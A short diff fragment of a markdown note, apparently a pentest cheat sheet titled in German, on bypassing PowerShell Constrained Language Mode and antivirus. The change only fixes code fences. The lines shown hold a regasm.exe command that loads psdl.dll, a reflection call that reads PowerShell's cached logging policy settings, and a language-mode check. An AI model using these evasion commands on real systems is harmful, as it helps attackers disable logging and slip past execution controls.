@@ -41,9 +41,9 @@ CLM-Bypass und AV-Bypass mit psdl.dll und Process Mitigation Policy - MicrosoftS
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe /U psdl.dll
 ```
 Powershell Logging
-´´´
+```
 [ref].Assembly.GetType('System.Management.Automation.Utils').GetField('cachedGroupPolicySettings','NonPublic,Static').GetValue("")
-´´´
+```
 LanguageMode
 ```
 $ExecutionContext.Session.State.LanguageMode 
